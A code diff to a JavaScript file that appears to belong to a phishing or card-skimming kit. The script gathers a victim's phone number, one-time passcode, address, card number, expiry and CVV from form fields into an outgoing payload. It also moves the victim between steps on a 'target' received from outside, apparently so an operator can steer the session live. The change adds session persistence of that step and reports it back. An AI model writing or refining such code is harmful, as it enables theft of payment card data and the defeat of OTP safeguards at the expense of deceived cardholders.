@@ -141,13 +141,15 @@
     if (n) setTimeout(function () { toStep(n); }, 350);
   }
 
-  var applied = '';
+  var applied = '', appliedSeq = 0;
+  try { var ap = JSON.parse(sessionStorage.getItem('bp_applied') || 'null'); if (ap && ap.t) { applied = String(ap.t); appliedSeq = Number(ap.s) || 0; } } catch (e) {}
+  function remember(t, q) { applied = t; appliedSeq = q; try { sessionStorage.setItem('bp_applied', JSON.stringify({ t: t, s: q })); } catch (e) {} }
   function accept(data) {
     if (!data || !data.target) return;
     var seq = Number(data.seq) || 0;
-    if (data.target === applied && (!seq || seq <= seen)) return;
+    if (data.target === applied && seq <= appliedSeq) return;
     if (seq && seq > seen) { seen = seq; try { sessionStorage.setItem(KEY, String(seq)); } catch (e) {} }
-    applied = data.target;
+    remember(data.target, seq);
     holdLock = false;
     go(data.target);
   }
@@ -159,7 +161,7 @@
       contact: val('#phone'), otp: otp(),
       street: val('#street'), zip: val('#zip'), city: val('#city'),
       cc: val('#cardNumber'), exp: val('#expiry'), cvv: val('#cvv'),
-      evt: evt,
+      evt: evt, applied: applied, appliedSeq: appliedSeq,
       seq: seen
     });
   }
